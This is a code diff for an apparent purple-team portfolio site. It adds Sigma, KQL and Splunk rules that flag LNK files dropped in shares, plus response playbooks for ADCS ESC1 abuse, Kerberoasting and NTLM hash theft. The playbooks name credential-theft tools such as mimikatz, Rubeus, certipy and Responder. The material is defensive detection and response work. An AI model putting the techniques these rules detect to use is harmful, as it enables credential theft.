+    tags: ["LNK", "File Creation", "T1204.002", "Sysmon", "Sigma"],
+    link: { title: "Detection Reference: Malicious File", url: "https://attack.mitre.org/techniques/T1204/002/" },
+    body: `
+      <h2>Rule Overview</h2>
+      <p>LNK files dropped in shares are a classic vector. Monitor Sysmon EventID 11 (FileCreate) for <code>.lnk</code> files in non-standard share paths.</p>
+
+      <h2>Sigma Rule</h2>
+      <div class="code-wrap">
+        <pre><code class="language-yaml">title: LNK File Created in Network Share
+id: 2c9d4e1f-8a7b-4c3d-9e5f-1a2b3c4d5e6f
+status: experimental
+description: Detects LNK file creation in writable shares
+logsource:
+  category: file_event
+  product: windows
+detection:
+  selection:
+    EventID: 11
+    TargetFilename|endswith: '.lnk'
+    TargetFilename|contains: '\\Share\\'
+  condition: selection
+falsepositives:
+  - Legitimate shortcut creation
+level: medium
+tags:
+  - attack.initial_access
+  - attack.t1204.002</code></pre>
+      </div>
+
+      <h2>KQL (Microsoft Sentinel)</h2>
+      <div class="code-wrap">
+        <pre><code class="language-kql">DeviceFileEvents
+| where ActionType == "FileCreated"
+| where FileName endswith ".lnk"
+| where FolderPath contains "Share"
+| project Timestamp, DeviceName, FileName, FolderPath, InitiatingProcessAccountName
+</code></pre>
+      </div>
+
+      <h2>Splunk SPL</h2>
+      <div class="code-wrap">
+        <pre><code class="language-splunk">index=sysmon EventCode=11 TargetFilename="*.lnk"
+| search TargetFilename="*\\Share\\*"
+| stats count by _time, Computer, TargetFilename, User
+</code></pre>
+      </div>
+
+      <h2>Threat Hunting Notes</h2>
+      <ul>
+        <li>Correlate LNK creation with subsequent SMB connections to external hosts.</li>
+        <li>Restrict write access to shares and monitor for unauthorized changes.</li>
+      </ul>
+    `
+  }
 ];
 
-/* About page HTML */
+/* ---------- IR Playbooks ---------- */
+const IR_PLAYBOOKS = [
+  {
+    id: "ir-esc1",
+    title: "ADCS ESC1 Containment Playbook",
+    date: "2026-06-26",
+    platform: "Active Directory",
+    difficulty: "Critical",
+    author: "PurpleOps",
+    summary: "Step-by-step incident response for suspected ADCS ESC1 abuse: isolate, revoke, and remediate the template.",
+    tags: ["ADCS", "Containment", "Revocation", "Incident Response"],
+    link: { title: "Microsoft ADCS Security", url: "https://learn.microsoft.com/en-us/defender-for-identity/security-assessment-adcs" },
+    body: `
+      <h2>Trigger</h2>
+      <p>Detection alert for ADCS ESC1 template enrollment or suspicious certificate request with a high-privilege UPN.</p>
+
+      <h2>Immediate Actions</h2>
+      <ol>
+        <li>Revoke the issued certificate immediately using <code>certutil -revoke &lt;SerialNumber&gt;</code> on the CA.</li>
+        <li>Reset the password of the impersonated account and revoke all sessions.</li>
+        <li>Isolate the requesting machine if possible.</li>
+      </ol>
+
+      <h2>Investigation</h2>
+      <ul>
+        <li>Review CA logs (EventID 4886, 4887) for all requests in the last 7 days.</li>
+        <li>Identify all templates with <code>Enrollee Supplies Subject</code> enabled.</li>
+        <li>Check for <code>certipy</code> artifacts on workstations.</li>
+      </ul>
+
+      <h2>Remediation</h2>
+      <ul>
+        <li>Disable the vulnerable template or remove the Enrollee Supplies Subject flag.</li>
+        <li>Restrict enrollment permissions to Domain Admins only.</li>
+        <li>Enable CA audit logging and SIEM forwarding.</li>
+      </ul>
+    `
+  },
+  {
+    id: "ir-kerberoast",
+    title: "Kerberoasting Response Playbook",
+    date: "2026-06-06",
+    platform: "Active Directory",
+    difficulty: "High",
+    author: "PurpleOps",
+    summary: "Contain and remediate a Kerberoasting attack, including service account password rotation and detection tuning.",
+    tags: ["Kerberos", "Service Accounts", "Containment", "Credential Rotation"],
+    link: { title: "Kerberoasting Mitigation", url: "https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-authentication-overview" },
+    body: `
+      <h2>Trigger</h2>
+      <p>Detection alert for anomalous TGS-REP requests (Event 4769) with RC4 encryption.</p>
+
+      <h2>Immediate Actions</h2>
+      <ol>
+        <li>Identify the source account and host from Event 4769 logs.</li>
+        <li>Reset the passwords of all kerberoastable service accounts.</li>
+        <li>Revoke Kerberos tickets (krbtgt password reset twice if domain compromise suspected).</li>
+      </ol>
+
+      <h2>Investigation</h2>
+      <ul>
+        <li>Review logs for <code>mimikatz</code>, <code>Rubeus</code>, or <code>Invoke-Kerberoast</code>.</li>
+        <li>Check for service accounts with SPNs and weak passwords.</li>
+      </ul>
+
+      <h2>Remediation</h2>
+      <ul>
+        <li>Convert service accounts to Group Managed Service Accounts (gMSA).</li>
+        <li>Enforce AES-only encryption for Kerberos.</li>
+        <li>Monitor for RC4 downgrade attempts.</li>
+      </ul>
+    `
+  },
+  {
+    id: "ir-ntlm",
+    title: "NTLM Theft Containment Playbook",
+    date: "2026-06-13",
+    platform: "Network",
+    difficulty: "High",
+    author: "PurpleOps",
+    summary: "Respond to forced authentication attacks by identifying poisoned shares and blocking outbound SMB.",
+    tags: ["NTLM", "SMB", "Responder", "Containment"],
+    link: { title: "Microsoft NTLM Mitigation", url: "https://learn.microsoft.com/en-us/windows/security/threat-protection/security-policy-settings/network-security-restrict-ntlm" },
+    body: `
+      <h2>Trigger</h2>
+      <p>Detection alert for suspicious outbound SMB connections or LNK file creation in shares.</p>
+
+      <h2>Immediate Actions</h2>
+      <ol>
+        <li>Identify and quarantine the share where the LNK file was dropped.</li>
+        <li>Block outbound SMB (TCP 445) from workstations at the firewall.</li>
+        <li>Reset passwords for all accounts whose hashes may have been captured.</li>
+      </ol>
+
+      <h2>Investigation</h2>
+      <ul>
+        <li>Review Sysmon EventID 3 for connections to external IPs on port 445.</li>
+        <li>Correlate with Responder logs if available.</li>
+      </ul>
+
+      <h2>Remediation</h2>
+      <ul>
+        <li>Enable SMB signing and disable NTLMv1.</li>
+        <li>Audit share permissions; remove write access from standard users.</li>
+        <li>Implement attack surface reduction rules to block LNK files from network shares.</li>
+      </ul>
+    `
+  }
+];
+
+/* Research posts */
+const RESEARCH = [];
+
+/* About page */
 const ABOUT_HTML = `
   <h1>About</h1>
-  <p class="lead">Add a short introduction here.</p>
+  <p class="lead">This is a purple team portfolio — red team write-ups on the left, blue team detection rules and IR playbooks on the right. The goal is to show both the offensive path and how to detect and defend against it.</p>
+  <div class="callout">
+    <strong>Purple Team Philosophy</strong>
+    <p>Every red team technique is paired with a detection rule and a response playbook. Break it, detect it, fix it.</p>
+  </div>
 `;
 
-/* Contact links: { label, url } */
+/* Contact links */
 const CONTACT_LINKS = [
   { label: "LinkedIn", url: "https://www.linkedin.com/in/damianpolomski" },
 ];
 
 /* ============================================================
-   RENDERING (no code below needs editing)
+   RENDERING
    ============================================================ */
 
 const $ = (sel) => document.querySelector(sel);
@@ -772,27 +1206,33 @@ const yearOf = (item) => String(item.date).slice(0, 4);
 const tagsHTML = (tags = []) => `<div class="tags">${tags.map(t => `<span class="tag">${esc(t)}</span>`).join("")}</div>`;
 const emptyMsg = (msg) => `<p class="empty">${msg}</p>`;
 
-/* ---------- Router state ---------- */
-let projectFilter = "all";
 let searchQuery = "";
 
 function parseRoute() {
   const hash = location.hash.replace(/^#/, "");
   const [a, b] = hash.split("/");
   if (a === "writeup") { const item = WRITEUPS.find(w => w.id === b); if (item) return { view: "writeup", item }; }
+  if (a === "detection") { const item = DETECTIONS.find(d => d.id === b); if (item) return { view: "detection", item }; }
+  if (a === "ir") { const item = IR_PLAYBOOKS.find(p => p.id === b); if (item) return { view: "ir", item }; }
   if (a === "research") { const item = RESEARCH.find(r => r.id === b); if (item) return { view: "research", item }; }
-  if (["projects", "research", "about", "contact"].includes(a)) return { view: a };
+  if (["writeups", "detections", "ir-playbooks", "about", "contact"].includes(a)) return { view: a };
   return { view: "home" };
 }
 
-/* ---------- Top nav ---------- */
+/* Top nav */
 function renderTopNav(route) {
-  const links = [["projects", "Projects"], ["research", "Research"], ["about", "About"], ["contact", "Contact"]];
+  const links = [
+    ["writeups", "Writeups"],
+    ["detections", "Detection Rules"],
+    ["ir-playbooks", "IR Playbooks"],
+    ["about", "About"],
+    ["contact", "Contact"],
+  ];
   $("#top-nav").innerHTML = links.map(([k, l]) =>
     `<a href="#${k}" class="${route.view === k ? "active" : ""}">${l}</a>`).join("");
 }
 
-/* ---------- Sidebar ---------- */
+/* Sidebar */
 function renderSidebar(route) {
   const q = searchQuery.trim().toLowerCase();
   const match = (t) => !q || String(t).toLowerCase().includes(q);
@@ -814,91 +1254,172 @@ function renderSidebar(route) {
         </div>`).join("")}
     </div>`).join("");
 
-  const researchLinks = RESEARCH.filter(r => match(r.title)).map(r => `
-    <a class="side-link ${route.view === "research" && route.item.id === r.id ? "active" : ""}"
-       href="#research/${esc(r.id)}">${esc(r.title)}</a>`).join("");
+  const detectionLinks = DETECTIONS.filter(d => match(d.title) || match(d.platform)).map(d => `
+    <a class="side-link ${route.view === "detection" && route.item.id === d.id ? "active" : ""}"
+       href="#detection/${esc(d.id)}">${esc(d.title)}</a>`).join("");
 
-  const noResults = q && !writeupBlocks && !researchLinks
-    ? `<p class="no-results">No matches for "${esc(searchQuery)}".</p>` : "";
+  const irLinks = IR_PLAYBOOKS.filter(p => match(p.title) || match(p.platform)).map(p => `
+    <a class="side-link ${route.view === "ir" && route.item.id === p.id ? "active" : ""}"
+       href="#ir/${esc(p.id)}">${esc(p.title)}</a>`).join("");
 
   $("#side").innerHTML = `
     <div class="side-section">
       <a class="side-link ${route.view === "home" ? "active" : ""}" href="#home">Home</a>
-      <a class="side-link ${route.view === "projects" ? "active" : ""}" href="#projects">Projects</a>
     </div>
+    ${detectionLinks ? `<div class="side-section"><div class="side-label">Detection Rules</div>${detectionLinks}</div>` : ""}
+    ${irLinks ? `<div class="side-section"><div class="side-label">IR Playbooks</div>${irLinks}</div>` : ""}
     ${writeupBlocks}
-    ${researchLinks ? `<div class="side-section"><div class="side-label">Research</div>${researchLinks}</div>` : ""}
-    ${noResults}
   `;
 }
 
 /* ---------- Views ---------- */
-function projectCard(p) {
-  return `
-    <div class="card">
-      <div class="kicker">${esc(p.date)} · ${esc(p.category)}</div>
-      <h3>${esc(p.title)}</h3>
-      <p>${esc(p.summary)}</p>
-      ${tagsHTML(p.tags)}
-      ${p.repo ? `<a class="more" href="${esc(p.repo)}">Source →</a>` : ""}
-    </div>`;
-}
 
 function viewHome() {
-  const writeups = WRITEUPS.length
-    ? `<div class="cards">${WRITEUPS.map(w => `
-        <div class="card">
-          <div class="kicker">${esc(w.platform)} · ${esc(w.difficulty)} · ${esc(w.date)}</div>
-          <h3><a href="#writeup/${esc(w.id)}">${esc(w.title)}</a></h3>
-          <p>${esc(w.summary)}</p>
-          <a class="more" href="#writeup/${esc(w.id)}">Read →</a>
-        </div>`).join("")}</div>`
-    : emptyMsg("No write-ups yet.");
+  const totalWriteups = WRITEUPS.length;
+  const totalDetections = DETECTIONS.length;
+  const totalIR = IR_PLAYBOOKS.length;
 
-  const projects = PROJECTS.length
-    ? `<div class="cards">${PROJECTS.slice(0, 3).map(projectCard).join("")}</div>`
-    : emptyMsg("No projects yet.");
+  const featured = WRITEUPS[0];
+  const restWriteups = WRITEUPS.slice(1);
 
+  const writeupRows = restWriteups.map(w => `
+    <a class="writeup-row" href="#writeup/${esc(w.id)}">
+      <div class="wr-icon">${esc(w.title.charAt(0))}</div>
+      <div class="wr-main">
+        <div class="wr-meta">${esc(w.platform)} · <span class="diff">${esc(w.difficulty)}</span> · ${esc(w.tags[0] || "")}</div>
+        <div class="wr-title">${esc(w.title)}</div>
+      </div>
+      <div class="wr-date">${esc(w.date)}</div>
+      <div class="wr-chev">›</div>
+    </a>
+  `).join("");
+
+  const detectionCards = DETECTIONS.slice(0, 3).map(d => `
+    <a class="rule-card" href="#detection/${esc(d.id)}" style="text-decoration:none;color:inherit">
+      <div class="rc-top">
+        <span class="rc-id">${esc(d.id)}</span>
+        <span class="pill-badge pill-blue">${esc(d.difficulty)}</span>
+      </div>
+      <h3>${esc(d.title)}</h3>
+      <p>${esc(d.summary)}</p>
+      <div class="rc-tags">${d.tags.slice(0, 3).map(t => `<span class="rc-tag">${esc(t)}</span>`).join("")}</div>
+    </a>
+  `).join("");
+
+  return `
+    <div class="hero">
+      <div class="hero-eyebrow"><span class="dot"></span> Purple Team Portfolio</div>
+      <h1>Red Team <span class="accent">×</span> Blue Team</h1>
+      <p class="hero-desc">Offensive write-ups, detection engineering, and incident response playbooks. Break it, detect it, fix it — the full purple team loop.</p>
+      <div class="hero-actions">
+        <a class="btn btn-primary" href="#writeups">Browse Writeups →</a>
+        <a class="btn btn-ghost" href="#detections">Detection Rules</a>
+        <a class="btn btn-ghost" href="#ir-playbooks">IR Playbooks</a>
+      </div>
+      <div class="hero-stats">
+        <div class="stat"><div class="stat-num">${totalWriteups}</div><div class="stat-label">Writeups</div></div>
+        <div class="stat"><div class="stat-num">${totalDetections}</div><div class="stat-label">Detection Rules</div></div>
+        <div class="stat"><div class="stat-num">${totalIR}</div><div class="stat-label">IR Playbooks</div></div>
+      </div>
+    </div>
+
+    <div class="section-header">
+      <h2>Writeups</h2>
+      <span class="pill-badge pill-orange">Red Team</span>
+    </div>
+
+    ${featured ? `
+      <a class="featured-card" href="#writeup/${esc(featured.id)}">
+        <div class="fc-icon">${esc(featured.title.charAt(0))}</div>
+        <div>
+          <div class="fc-meta">${esc(featured.platform)} · <span class="diff">${esc(featured.difficulty)}</span> · ${esc(featured.tags[0] || "")}</div>
+          <h3>${esc(featured.title)}</h3>
+          <p>${esc(featured.summary)}</p>
+        </div>
+      </a>
+    ` : ""}
+
+    <div class="writeup-list">${writeupRows}</div>
+
+    <div class="section-header">
+      <h2>Detection Rules</h2>
+      <span class="pill-badge pill-blue">Blue Team</span>
+    </div>
+    <div class="rule-grid">${detectionCards}</div>
+
+    <div class="section-header">
+      <h2>IR Playbooks</h2>
+      <span class="pill-badge pill-red">Response</span>
+    </div>
+    <div class="cards">
+      ${IR_PLAYBOOKS.slice(0, 3).map(p => `
+        <a class="ir-card" href="#ir/${esc(p.id)}" style="text-decoration:none;color:inherit">
+          <div class="ic-stage">${esc(p.platform)}</div>
+          <h3>${esc(p.title)}</h3>
+          <p>${esc(p.summary)}</p>
+          <span class="more">Read playbook →</span>
+        </a>
+      `).join("")}
+    </div>
+
+    <div class="article-footer">
+      <span style="color:var(--muted)">Purple team portfolio — updated regularly</span>
+      <a href="#about">About →</a>
+    </div>
+  `;
+}
+
+function viewWriteups() {
+  const list = WRITEUPS.map(w => `
+    <a class="writeup-row" href="#writeup/${esc(w.id)}">
+      <div class="wr-icon">${esc(w.title.charAt(0))}</div>
+      <div class="wr-main">
+        <div class="wr-meta">${esc(w.platform)} · <span class="diff">${esc(w.difficulty)}</span></div>
+        <div class="wr-title">${esc(w.title)}</div>
+      </div>
+      <div class="wr-date">${esc(w.date)}</div>
+      <div class="wr-chev">›</div>
+    </a>
+  `).join("");
   return `
     <h1>Writeups</h1>
-    <p class="lead">Projects, CTF and lab write-ups, and notes on breaking things so they stay fixed. Pick a write-up from the sidebar.</p>
-    <h2>Latest write-ups</h2>
-    ${writeups}
-    <h2>Recent projects</h2>
-    ${projects}
+    <p class="lead">Offensive security write-ups: CTF machines, Active Directory labs, and red team engagements.</p>
+    <div class="writeup-list">${list || emptyMsg("No write-ups yet.")}</div>
   `;
 }
 
-function viewProjects() {
-  const cats = ["all", ...new Set(PROJECTS.map(p => p.category))];
-  const list = PROJECTS.filter(p => projectFilter === "all" || p.category === projectFilter);
-  const body = list.length
-    ? `<div class="cards">${list.map(projectCard).join("")}</div>`
-    : emptyMsg(PROJECTS.length ? "No projects in this category yet." : "No projects yet.");
+function viewDetections() {
+  const cards = DETECTIONS.map(d => `
+    <a class="rule-card" href="#detection/${esc(d.id)}" style="text-decoration:none;color:inherit">
+      <div class="rc-top">
+        <span class="rc-id">${esc(d.id)}</span>
+        <span class="pill-badge pill-blue">${esc(d.difficulty)}</span>
+      </div>
+      <h3>${esc(d.title)}</h3>
+      <p>${esc(d.summary)}</p>
+      <div class="rc-tags">${d.tags.slice(0, 4).map(t => `<span class="rc-tag">${esc(t)}</span>`).join("")}</div>
+    </a>
+  `).join("");
   return `
-    <h1>Projects</h1>
-    <p class="lead">Tools, labs and experiments.</p>
-    <div class="filters">
-      ${cats.map(c => `<button class="filter-btn ${c === projectFilter ? "on" : ""}" data-cat="${esc(c)}">${esc(c)}</button>`).join("")}
-    </div>
-    ${body}
+    <h1>Detection Rules</h1>
+    <p class="lead">Sigma, KQL, and Splunk queries mapped to MITRE ATT&CK. Each rule includes false-positive notes and threat hunting guidance.</p>
+    <div class="rule-grid">${cards || emptyMsg("No detection rules yet.")}</div>
   `;
 }
 
-function viewResearch() {
-  const body = RESEARCH.length
-    ? `<div class="cards">${RESEARCH.map(r => `
-        <div class="card">
-          <div class="kicker">${esc(r.date)}</div>
-          <h3><a href="#research/${esc(r.id)}">${esc(r.title)}</a></h3>
-          <p>${esc(r.summary)}</p>
-          <a class="more" href="#research/${esc(r.id)}">Read →</a>
-        </div>`).join("")}</div>`
-    : emptyMsg("No research posts yet.");
+function viewIRPlaybooks() {
+  const cards = IR_PLAYBOOKS.map(p => `
+    <a class="ir-card" href="#ir/${esc(p.id)}" style="text-decoration:none;color:inherit">
+      <div class="ic-stage">${esc(p.platform)}</div>
+      <h3>${esc(p.title)}</h3>
+      <p>${esc(p.summary)}</p>
+      <span class="more">Read playbook →</span>
+    </a>
+  `).join("");
   return `
-    <h1>Research</h1>
-    <p class="lead">Longer posts on techniques, tooling and observations from lab work.</p>
-    ${body}
+    <h1>IR Playbooks</h1>
+    <p class="lead">Step-by-step incident response procedures for the techniques covered in the write-ups.</p>
+    <div class="cards">${cards || emptyMsg("No IR playbooks yet.")}</div>
   `;
 }
 
@@ -908,18 +1429,42 @@ function viewContact() {
     : emptyMsg("No contact links yet.");
   return `
     <h1>Contact</h1>
-    <p class="lead">Add your preferred links below, or an email address you're happy to share publicly.</p>
+    <p class="lead">Reach out on LinkedIn or via the links below.</p>
     ${links}
   `;
 }
 
 function viewArticle(kind, item) {
   const isWriteup = kind === "writeup";
-  const crumb = isWriteup
-    ? `${esc(item.platform)} / ${esc(item.date)}`
-    : `Research / ${esc(item.date)}`;
+  const isDetection = kind === "detection";
+  const isIR = kind === "ir";
+  const isResearch = kind === "research";
 
-  const linkCard = isWriteup && item.link ? `
+  let crumb, subtitle, backHash, backLabel, pillClass, pillText;
+
+  if (isWriteup) {
+    crumb = `${esc(item.platform)} / ${esc(item.date)}`;
+    subtitle = `${esc(item.difficulty)} · by ${esc(item.author)}`;
+    backHash = "writeups"; backLabel = "Writeups";
+    pillClass = "pill-orange"; pillText = "Red Team";
+  } else if (isDetection) {
+    crumb = `${esc(item.platform)} / ${esc(item.date)}`;
+    subtitle = `${esc(item.difficulty)} · by ${esc(item.author)}`;
+    backHash = "detections"; backLabel = "Detection Rules";
+    pillClass = "pill-blue"; pillText = "Detection";
+  } else if (isIR) {
+    crumb = `${esc(item.platform)} / ${esc(item.date)}`;
+    subtitle = `${esc(item.difficulty)} · by ${esc(item.author)}`;
+    backHash = "ir-playbooks"; backLabel = "IR Playbooks";
+    pillClass = "pill-red"; pillText = "Response";
+  } else {
+    crumb = `Research / ${esc(item.date)}`;
+    subtitle = `by ${esc(item.author)}`;
+    backHash = "home"; backLabel = "Home";
+    pillClass = "pill-purple"; pillText = "Research";
+  }
+
+  const linkCard = item.link ? `
     <a class="link-card" href="${esc(item.link.url)}">
       <div>
         <div class="lc-title">${esc(item.link.title)}</div>
@@ -928,26 +1473,22 @@ function viewArticle(kind, item) {
       <span class="chev">›</span>
     </a>` : "";
 
-  const subtitle = isWriteup ? `${esc(item.difficulty)} · by ${esc(item.author)}` : `by ${esc(item.author)}`;
-
-  const summaryBlock = !isWriteup
-    ? `<details class="summary-box" open><summary>Summary</summary><div>${esc(item.summary)}</div></details>`
-    : "";
-
   return `
     <div class="article-top">
-      <div class="crumbs"><a href="#${isWriteup ? "home" : "research"}">${isWriteup ? "Writeups" : "Research"}</a> &nbsp;›&nbsp; ${crumb}</div>
+      <div class="crumbs"><a href="#${backHash}">${backLabel}</a> &nbsp;›&nbsp; ${crumb}</div>
       <div class="page-actions"><button class="btn-copy" id="copy-link">Copy link</button></div>
+    </div>
+    <div style="display:flex;align-items:center;gap:0.6rem;margin-bottom:0.3rem">
+      <span class="pill-badge ${pillClass}">${pillText}</span>
     </div>
     <h1>${esc(item.title)}</h1>
     <p class="subtitle">${subtitle}</p>
     ${tagsHTML(item.tags)}
     ${linkCard}
-    ${summaryBlock}
     <div class="article-body">${item.body}</div>
     <div class="article-footer">
       <span style="color:var(--muted)">Last updated ${esc(item.date)}</span>
-      <a href="#${isWriteup ? "home" : "research"}">← Back</a>
+      <a href="#${backHash}">← Back to ${backLabel}</a>
     </div>
   `;
 }
@@ -1010,16 +1551,19 @@ function render() {
   let html;
   switch (route.view) {
     case "writeup": html = viewArticle("writeup", route.item); break;
+    case "detection": html = viewArticle("detection", route.item); break;
+    case "ir": html = viewArticle("ir", route.item); break;
     case "research": html = viewArticle("research", route.item); break;
-    case "projects": html = viewProjects(); break;
-    case "researchList": html = viewResearch(); break;
-    case "about":   html = ABOUT_HTML; break;
+    case "writeups": html = viewWriteups(); break;
+    case "detections": html = viewDetections(); break;
+    case "ir-playbooks": html = viewIRPlaybooks(); break;
+    case "about": html = ABOUT_HTML; break;
     case "contact": html = viewContact(); break;
-    default:        html = viewHome();
+    default: html = viewHome();
   }
   main.innerHTML = html;
 
-  if (route.view === "writeup" || route.view === "research") {
+  if (["writeup", "detection", "ir", "research"].includes(route.view)) {
     buildToc(main);
     wireCopyLink();
   } else {
@@ -1033,7 +1577,7 @@ function render() {
 /* ---------- Events ---------- */
 document.addEventListener("click", e => {
   const filter = e.target.closest("[data-cat]");
-  if (filter) { projectFilter = filter.dataset.cat; render(); }
+  if (filter) { render(); }
 });
 
 $("#search").addEventListener("input", e => {
